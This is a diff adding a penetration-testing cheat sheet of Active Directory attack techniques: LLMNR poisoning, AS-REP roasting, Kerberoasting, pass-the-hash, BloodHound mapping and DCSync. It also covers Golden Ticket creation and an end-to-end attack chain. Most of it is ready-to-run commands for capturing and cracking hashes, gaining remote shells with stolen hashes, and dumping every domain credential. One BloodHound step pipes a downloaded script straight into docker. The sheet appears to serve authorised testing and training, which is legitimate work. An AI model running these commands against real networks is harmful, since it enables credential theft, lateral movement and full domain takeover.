@@ -1,0 +1,262 @@
+================================================================================
+                        ACTIVE DIRECTORY ATTACK TECHNIQUES
+================================================================================
+
+--------------------------------------------------------------------------------
+1. LLMNR/NBT-NS POISONING
+--------------------------------------------------------------------------------
+    sudo responder -I eth0 -dwv
+    
+    *Captures NTLMv1/NTLMv2 hashes from the network by responding to broadcast 
+     name resolution requests
+
+WHEN TO USE:
+    - Early engagement phase when you have network access but no credentials
+    - Internal network assessments where LLMNR/NBT-NS isn't disabled
+    - Passive credential harvesting without triggering alerts
+
+WORKFLOW:
+    1. Connect to the internal network (physically or via VPN/pivot)
+    2. Start Responder: sudo responder -I eth0 -dwv
+    3. Wait for machines to broadcast name resolution requests
+    4. Responder answers and captures authentication attempts
+    5. Crack captured hashes with hashcat:
+       hashcat -m 5600 hash.txt wordlist.txt   (NTLMv2)
+       hashcat -m 5500 hash.txt wordlist.txt   (NTLMv1)
+
+ADDITIONAL OPTIONS:
+    sudo responder -I eth0 -wrf        # Enable WPAD rogue proxy + fingerprinting
+    sudo responder -I eth0 -A          # Analyze mode (passive, no poisoning)
+
+NOTES:
+    - Works because Windows falls back to LLMNR/NBT-NS when DNS fails
+    - NTLMv1 is easier to crack than NTLMv2
+    - Logs stored in /usr/share/responder/logs/
+
+--------------------------------------------------------------------------------
+2. AS-REP ROASTING
+--------------------------------------------------------------------------------
+    GetNPUsers.py DOMAIN/ -usersfile users.txt -format hashcat
+    GetNPUsers.py DOMAIN/ -usersfile users.txt -format john -outputfile asrep.txt
+
+    *Attacks users with "Do not require Kerberos preauthentication" enabled
+
+WHEN TO USE:
+    - When you have a list of valid domain usernames
+    - No credentials required - can be done unauthenticated
+    - Looking for quick wins on misconfigured accounts
+
+WORKFLOW:
+    1. Enumerate valid usernames via:
+       - OSINT (LinkedIn, email harvesting)
+       - Kerbrute: kerbrute userenum -d DOMAIN users.txt --dc DC_IP
+       - RID cycling if anonymous access is allowed
+    2. Run GetNPUsers against the user list:
+       GetNPUsers.py corp.local/ -usersfile users.txt -format hashcat -outputfile asrep.txt
+    3. Crack the AS-REP hash:
+       hashcat -m 18200 asrep.txt wordlist.txt
+
+WITH VALID CREDENTIALS (enumerate all vulnerable users):
+    GetNPUsers.py corp.local/jsmith:Password123 -request -outputfile asrep.txt
+
+NOTES:
+    - Targets accounts with DONT_REQUIRE_PREAUTH flag set
+    - Service accounts and old accounts often have this misconfiguration
+    - Hash type 18200 in hashcat
+
+--------------------------------------------------------------------------------
+3. KERBEROASTING
+--------------------------------------------------------------------------------
+    GetUserSPNs.py DOMAIN/USER:PASS -request
+    GetUserSPNs.py DOMAIN/USER:PASS -request -outputfile kerberoast.txt
+
+    *Requests TGS tickets for service accounts to crack offline
+
+WHEN TO USE:
+    - When you have valid domain credentials (even low-privileged)
+    - Targeting service accounts which often have weak passwords
+    - Service accounts frequently have elevated privileges
+
+WORKFLOW:
+    1. Obtain valid domain credentials (any user works)
+    2. Enumerate SPNs and request tickets:
+       GetUserSPNs.py corp.local/jsmith:Password123 -request -outputfile tgs.txt
+    3. Crack the TGS tickets offline:
+       hashcat -m 13100 tgs.txt wordlist.txt
+
+ALTERNATIVE TOOLS:
+    # From Windows with Rubeus
+    Rubeus.exe kerberoast /outfile:tgs.txt
+    
+    # PowerShell
+    Invoke-Kerberoast -OutputFormat Hashcat | Out-File tgs.txt
+
+TARGETED KERBEROASTING (specific SPN):
+    GetUserSPNs.py corp.local/jsmith:Password123 -request-user sqlservice
+
+NOTES:
+    - Any authenticated user can request TGS tickets for any SPN
+    - Service accounts often run with high privileges (SQL, Exchange, etc.)
+    - Hash type 13100 (RC4) or 19600/19700 (AES) in hashcat
+
+--------------------------------------------------------------------------------
+4. PASS-THE-HASH (PTH)
+--------------------------------------------------------------------------------
+    evil-winrm -i IP -u USER -H HASH 
+
+    *Logging in without a password using the NTLM hash directly
+
+WHEN TO USE:
+    - When you have an NTLM hash but cannot crack it
+    - Lateral movement to other machines where the user has access
+    - Accessing systems where the compromised user is local admin
+
+WORKFLOW:
+    1. Obtain NTLM hash via:
+       - SAM dump (secretsdump, mimikatz)
+       - LSASS dump (mimikatz sekurlsa::logonpasswords, procdump + pypykatz)
+       - secretsdump.py against a target (extracts SAM/LSA/NTDS)
+    2. Use the hash to authenticate:
+       evil-winrm -i 192.168.1.100 -u administrator -H 31d6cfe0d16ae931b73c59d7e0c089c0
+    3. You now have a shell as that user
+
+ALTERNATIVE PTH TOOLS:
+    # PSExec style
+    psexec.py DOMAIN/USER@IP -hashes LM:NTLM
+    psexec.py corp.local/admin@192.168.1.100 -hashes :31d6cfe0d16ae931b73c59d7e0c089c0
+    
+    # WMI execution
+    wmiexec.py DOMAIN/USER@IP -hashes LM:NTLM
+    
+    # SMB execution
+    smbexec.py DOMAIN/USER@IP -hashes LM:NTLM
+    
+    # NetExec (spray across network) - successor to CrackMapExec
+    nxc smb 192.168.1.0/24 -u admin -H HASH --local-auth
+
+NOTES:
+    - NTLM hash format: LM:NT (often LM is empty: aad3b435b51404eeaad3b435b51404ee)
+    - evil-winrm -H takes only the NT hash; Impacket tools take LM:NT format
+    - PTH works because NTLM auth uses the hash, not the plaintext password
+    - Net-NTLMv1/v2 hashes (from Responder) CANNOT be used for PTH - must be cracked first
+    - Check if user is local admin on other machines for lateral movement
+
+--------------------------------------------------------------------------------
+5. BLOODHOUND (RECONNAISSANCE)
+--------------------------------------------------------------------------------
+    bloodhound-python -c ALL -u USER -p PASS -d DOMAIN -ns IP
+
+    *Maps attack paths, relationships, and privilege escalation routes
+
+WHEN TO USE:
+    - Immediately after obtaining domain credentials
+    - Identifying shortest path to Domain Admin
+    - Finding ACL misconfigurations and delegation issues
+    - Mapping trust relationships
+
+WORKFLOW (BloodHound CE - current version):
+    1. Collect domain data with bloodhound-python (from Linux):
+       bloodhound-python -c ALL -u jsmith -p Password123 -d corp.local -ns 192.168.1.10
+    2. Start BloodHound CE (Docker):
+       curl -L https://ghst.ly/getbhce | docker compose -f - up
+    3. Access the web UI (https://localhost:8080) and upload ZIP/JSON files
+    4. Run pre-built queries:
+       - "Find Shortest Paths to Domain Admins"
+       - "Find Principals with DCSync Rights"
+       - "Find Kerberoastable Users with paths to DA"
+
+WORKFLOW (Legacy BloodHound - still functional but no longer updated):
+    1. Collect data with bloodhound-python or SharpHound
+    2. Start neo4j database: sudo neo4j console
+    3. Launch BloodHound GUI and import the JSON files
+
+ALTERNATIVE COLLECTORS:
+    # SharpHound (from Windows - more complete data)
+    SharpHound.exe -c All
+    SharpHound.exe -c All --ldapusername USER --ldappassword PASS
+    
+    # PowerShell version
+    Import-Module SharpHound.ps1
+    Invoke-BloodHound -CollectionMethod All
+
+COLLECTION METHODS:
+    -c All          # Everything (recommended)
+    -c DCOnly       # Only from Domain Controller (stealthier)
+    -c Session      # User sessions only
+    -c ACL          # ACL data only
+
+NOTES:
+    - SharpHound collects more complete data than bloodhound-python
+    - Look for: GenericAll, GenericWrite, WriteDacl, WriteOwner permissions
+    - Pay attention to: Unconstrained delegation, RBCD opportunities
+
+--------------------------------------------------------------------------------
+6. DCSYNC (DOMAIN HASH DUMP)
+--------------------------------------------------------------------------------
+    secretsdump.py DOMAIN/USER:PASS@IP
+    secretsdump.py corp.local/admin:Password123@192.168.1.10
+
+    *Simulates a Domain Controller to replicate and dump all domain hashes
+
+WHEN TO USE:
+    - When you have Domain Admin or equivalent privileges
+    - User has "Replicating Directory Changes" rights (DCSync rights)
+    - Final stage to achieve full domain compromise
+
+WORKFLOW:
+    1. Obtain DA credentials or account with DCSync rights
+    2. Run secretsdump against a Domain Controller:
+       secretsdump.py corp.local/administrator:P@ssw0rd@192.168.1.10
+    3. Collect all NTLM hashes including:
+       - All domain user hashes
+       - krbtgt hash (for Golden Ticket)
+       - Computer account hashes
+    4. Create Golden Ticket for persistence:
+       ticketer.py -nthash KRBTGT_HASH -domain-sid S-1-5-21-... -domain corp.local administrator
+
+ALTERNATIVE METHODS:
+    # From Windows with Mimikatz
+    mimikatz# lsadump::dcsync /domain:corp.local /all /csv
+    mimikatz# lsadump::dcsync /domain:corp.local /user:krbtgt
+    
+    # Dump specific user
+    secretsdump.py corp.local/admin:Pass@DC_IP -just-dc-user krbtgt
+
+SECRETSDUMP OPTIONS:
+    -just-dc              # Only DCSync, skip SAM/LSA
+    -just-dc-ntlm         # Only NTLM hashes (skip Kerberos keys)
+    -just-dc-user USER    # Dump specific user only
+    -outputfile dump      # Save to file
+
+NOTES:
+    - Requires: DS-Replication-Get-Changes + DS-Replication-Get-Changes-All
+    - Domain Admins, Enterprise Admins, and DCs have these rights by default
+    - krbtgt hash allows creating Golden Tickets (persistent domain access)
+
+================================================================================
+                            ATTACK FLOW SUMMARY
+================================================================================
+
+TYPICAL ATTACK CHAIN:
+
+    1. NETWORK ACCESS
+           |
+           v
+    2. LLMNR POISONING -----> Capture hashes, crack for initial creds
+           |
+           v
+    3. BLOODHOUND -----------> Map domain, find attack paths
+           |
+           v
+    4. AS-REP ROASTING ------> Target pre-auth disabled accounts
+           |
+           v
+    5. KERBEROASTING --------> Target service accounts
+           |
+           v
+    6. PASS-THE-HASH --------> Lateral movement with obtained hashes
+           |
+           v
+    7. DCSYNC ---------------> Full domain compromise, dump all hashes
+
+================================================================================ 
